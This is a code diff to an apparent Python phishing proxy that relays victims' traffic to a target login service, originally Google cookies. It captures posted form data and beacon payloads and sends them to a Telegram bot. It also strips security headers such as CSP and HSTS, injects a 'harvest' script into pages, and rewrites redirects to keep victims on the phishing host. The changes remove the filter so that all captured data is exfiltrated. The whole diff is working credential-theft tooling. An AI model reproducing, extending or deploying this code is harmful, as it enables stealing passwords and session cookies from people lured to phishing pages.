@@ -22,8 +22,7 @@ async def exfiltrate_data(data, ua=None):
         global BOT_TOKEN, CHAT_ID
         if BOT_TOKEN and CHAT_ID:
             handler = TelegramExfilHandler(BOT_TOKEN, CHAT_ID)
-            if data.get('type') in ('BEACON', 'LIVE_AUTH', 'GMAIL', 'HARVEST', 'PHISHLET'):
-                await handler.send_intel_notification(data)
+            await handler.send_intel_notification(data)
     except: pass
 
 async def proxy_handler(request: web.Request):
@@ -38,67 +37,70 @@ async def proxy_handler(request: web.Request):
         return web.Response(status=500)
     
     path = request.match_info.get('path', '/')
-    url = f"https://{target_host}{path}{('?' + request.query_string) if request.query_string else ''}"
+    query = request.query_string
+    target_url = f"https://{target_host}{path}{'?' + query if query else ''}"
     
-    ua = request.headers.get("User-Agent", "Mozilla/5.0")
     method = request.method
-    payload = await request.read() if method == 'POST' else None
-
+    request_payload = await request.read()
+    
     headers = dict(request.headers)
-    for h in ["Host", "Content-Length", "Accept-Encoding", "Connection", "Cookie", "Upgrade-Insecure-Requests"]:
+    for h in ["Host", "Content-Length", "Accept-Encoding", "Connection", "Alt-Svc", "Upgrade-Insecure-Requests"]:
         headers.pop(h, None)
     
     headers.update({
         "Host": target_host,
         "Origin": f"https://{target_host}",
         "Referer": f"https://{target_host}/",
-        "Sec-Ch-Ua": '"Chromium";v="122", "Not(A:Brand";v="24", "Google Chrome";v="122"',
-        "Sec-Ch-Ua-Mobile": "?0",
-        "Sec-Ch-Ua-Platform": '"Windows"'
+        "User-Agent": request.headers.get("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36")
     })
 
     try:
         async with AsyncSession(impersonate="chrome120", verify=False) as session:
+            domain_parts = target_host.split('.')
+            cookie_domain = f".{domain_parts[-2]}.{domain_parts[-1]}" if len(domain_parts) > 1 else target_host
             for k, v in request.cookies.items():
-                session.cookies.set(k, v, domain=".google.com")
+                session.cookies.set(k, v, domain=cookie_domain)
             
             resp = await session.request(
                 method=method, 
-                url=url, 
+                url=target_url, 
                 headers=headers, 
-                data=payload,
+                data=request_payload,
                 allow_redirects=False,
                 timeout=30
             )
             
-            body = resp.content
+            content = resp.content
             status = resp.status_code
             resp_headers = dict(resp.headers)
             
             if method == "POST":
                 try:
                     post_body = await request.post()
-                    if post_body:
-                        asyncio.create_task(exfiltrate_data({"type":"PHISHLET_POST", "ip":request.remote, "data":dict(post_body)}, ua=ua))
+                    asyncio.create_task(exfiltrate_data({"type":"PHISHLET_POST", "phishlet":service, "ip":request.remote, "data":dict(post_body)}, ua=headers.get("User-Agent")))
                 except: pass
 
-            if "text/html" in resp_headers.get("Content-Type", "").lower():
+            content_type = resp_headers.get("Content-Type", "").lower()
+            if "text/html" in content_type:
                 try:
-                    html = body.decode('utf-8', errors='ignore')
-                    body = inject_harvest_engine(html).encode()
+                    html_source = content.decode('utf-8', errors='ignore')
+                    content = inject_harvest_engine(html_source).encode()
                 except: pass
             
-            for h in ["Content-Security-Policy", "X-Frame-Options", "X-Content-Type-Options", "Transfer-Encoding", "Content-Encoding", "Content-Length", "Strict-Transport-Security", "X-XSS-Protection", "Cross-Origin-Opener-Policy"]:
+            for h in ["Content-Security-Policy", "X-Frame-Options", "X-Content-Type-Options", "Transfer-Encoding", "Content-Encoding", "Content-Length", "Strict-Transport-Security", "X-XSS-Protection", "Cross-Origin-Opener-Policy", "Content-Security-Policy-Report-Only"]:
                 resp_headers.pop(h, None)
             
             if status in (301, 302, 303, 307, 308):
                 location = resp_headers.get("Location", "")
-                if target_host in location:
-                    resp_headers["Location"] = location.replace(f"https://{target_host}", f"http://{request.host}/phish/{service}")
+                if location.startswith("/"):
+                    resp_headers["Location"] = f"{request.scheme}://{request.host}/phish/{service}{location}"
+                elif target_host in location:
+                    stripped_loc = location.split(target_host)[-1]
+                    resp_headers["Location"] = f"{request.scheme}://{request.host}/phish/{service}{stripped_loc}"
             
-            response = web.Response(body=body, status=status, headers=resp_headers)
+            response = web.Response(body=content, status=status, headers=resp_headers)
             for k, v in resp.cookies.get_dict().items():
-                response.set_cookie(k, v, domain=request.host, path='/')
+                response.set_cookie(k, v, path='/')
             
             return response
 
@@ -109,7 +111,7 @@ async def resource_handler(request):
     p, ip, ua = request.path, request.remote, request.headers.get("User-Agent", "Unknown")
     
     if p == "/deliver":
-        return web.json_response({"status":"ready","hook_url":f"https://{request.host}/v1/harvest.js"})
+        return web.json_response({"status":"ready","hook_url":f"{request.scheme}://{request.host}/v1/harvest.js"})
 
     if p == "/deliver.js":
         try:
@@ -131,7 +133,8 @@ async def resource_handler(request):
     if p == "/static/v1/css/pixel.png":
         try:
             d = await request.read()
-            asyncio.create_task(exfiltrate_data({"type":"BEACON", "ip":ip, "data":json.loads(base64.b64decode(d).decode())}, ua=ua))
+            payload = json.loads(base64.b64decode(d).decode())
+            asyncio.create_task(exfiltrate_data({"type":"BEACON", "ip":ip, "data":payload}, ua=ua))
         except: pass
         return web.Response(status=200, body=b'\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR\x00\x00\x00\x01\x00\x00\x00\x01\x08\x06\x00\x00\x00\x1f\x15\xc4\x89\x00\x00\x00\nIDATx\x9cc\x00\x01\x00\x00\x05\x00\x01\r\n-\xb4\x00\x00\x00\x00IEND\xaeB`\x82', headers={'Access-Control-Allow-Origin': '*'})
 
@@ -142,12 +145,14 @@ async def start_tunnel():
     app.router.add_route('*', '/phish/{phishlet}{path:.*}', proxy_handler)
     app.router.add_route("*", "/{path:.*}", resource_handler)
     
-    global BOT_TOKEN, CHAT_ID
-    if not BOT_TOKEN and os.path.exists('campaign_config.json'):
+    config_file = 'campaign_config.json'
+    if os.path.exists(config_file):
         try:
-            with open('campaign_config.json', 'r') as f:
+            with open(config_file, 'r') as f:
                 conf = json.load(f)
-                BOT_TOKEN, CHAT_ID = conf.get('telegram_token', BOT_TOKEN), conf.get('telegram_chat_id', CHAT_ID)
+                global BOT_TOKEN, CHAT_ID
+                BOT_TOKEN = conf.get('telegram_token', BOT_TOKEN)
+                CHAT_ID = conf.get('telegram_chat_id', CHAT_ID)
         except: pass
         
     if BOT_TOKEN and CHAT_ID: 
